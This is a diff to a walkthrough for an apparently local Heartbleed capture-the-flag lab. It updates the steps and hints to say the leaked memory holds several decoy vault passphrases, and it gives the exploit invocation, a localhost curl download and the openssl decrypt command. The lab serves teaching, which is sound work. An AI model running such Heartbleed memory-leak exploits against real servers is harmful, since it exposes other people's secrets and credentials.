@@ -28,20 +28,22 @@ with the passphrase** to recover the flag inside.
 ## Steps
 > Assumes the lab is already up. If not, see [docs/how-to-run.md](../../docs/how-to-run.md).
 ```bash
-# 1. leak memory and read the vault passphrase out of it
+# 1. leak memory and read the vault passphrases out of it
 docker compose run --rm attacker python3 heartbleedExploit.py vulnerable
 #    scan the ASCII column for vault=<passphrase> — run it a few times
+#    heads up: you'll see SEVERAL vault= values — only one actually decrypts;
+#    the rest are decoys. Try each until the plaintext comes out clean.
 
 # 2. download the published ciphertext (save it to a FILE with -o)
 curl -s http://localhost:8090/flag3.enc -o flag3.enc
 
-# 3. decrypt it with the leaked passphrase (see Hint 2 for the exact flags)
+# 3. decrypt it with a leaked passphrase (see Hint 2 for the exact flags)
 openssl enc -d -aes-256-cbc -md md5 -k '<leaked-passphrase>' -in flag3.enc
-#    the plaintext is the flag
+#    wrong passphrase -> error or garbage; the real one -> the flag as plaintext
 ```
 
 ## Hints
-<details><summary>Hint 1</summary>The value you want looks like <code>vault=vault-xxxxxxxx</code> in the ASCII column. The part after <code>vault=</code> is the passphrase — it is <b>not</b> the flag itself.</details>
+<details><summary>Hint 1</summary>The values you want look like <code>vault=vault-xxxxxxxx</code> in the ASCII column. The part after <code>vault=</code> is a passphrase — <b>not</b> the flag itself. The heap holds <b>several</b> and only one decrypts <code>flag3.enc</code>; a wrong one gives a "bad decrypt" error or garbage, so just try each until the plaintext is clean.</details>
 <details><summary>Hint 2</summary>The ciphertext was produced by OpenSSL 1.0.1f, which predates <code>-pbkdf2</code>: it used the old MD5-based key derivation. A modern <code>openssl</code> must be told to match it with <code>-md md5</code>, or the decrypt returns garbage. Full command: <code>openssl enc -d -aes-256-cbc -md md5 -k '&lt;passphrase&gt;' -in flag3.enc</code> (the "deprecated key derivation" warning is expected).</details>
 <details><summary>Hint 3</summary>Make sure you actually saved the ciphertext to a file: <code>curl -s http://localhost:8090/flag3.enc -o flag3.enc</code>. Decrypting a page you forgot to save, or an old copy from a previous boot, gives garbage — the passphrase and ciphertext must be from the same boot.</details>
 
